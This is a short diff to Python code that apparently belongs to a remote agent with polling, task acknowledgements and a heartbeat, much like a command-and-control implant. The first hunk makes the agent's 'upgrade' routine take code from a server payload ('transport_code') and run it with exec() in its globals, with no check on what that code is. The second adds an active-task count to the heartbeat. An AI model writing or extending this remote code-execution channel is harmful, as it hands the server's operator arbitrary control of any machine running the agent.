@@ -437,9 +437,20 @@ def _apply_pending_upgrade():
     if port:
         SERVER_PORT = port
         G["server_port"] = port
-    if payload.get("protocol"):
-        G["protocol"] = str(payload["protocol"])
-        G["globals"]["protocol"] = G["protocol"]
+    target_protocol = str(payload.get("protocol") or G.get("protocol") or "")
+    code = str(payload.get("transport_code") or "")
+    if code:
+        try:
+            exec(compile(code, "<transport-upgrade>", "exec"), globals())
+        except Exception:
+            G["upgrade_error"] = "transport injection failed"
+            return
+    if target_protocol and target_protocol not in _TRANSPORTS:
+        G["upgrade_error"] = f"transport for protocol {target_protocol!r} is not injected"
+        return
+    if target_protocol:
+        G["protocol"] = target_protocol
+        G["globals"]["protocol"] = target_protocol
     G["failures"] = 0
 
 def _outer_request(inner):
@@ -517,6 +528,7 @@ def _poll_once():
     for attempt in range(attempts):
         with G["lock"]:
             task_ack = list(G["pending_task_acks"])
+            G["heartbeat"]["active_tasks"] = len(G["active_tasks"])
         sent_acks = set(task_ack)
         inner = {
             "kind": "poll",
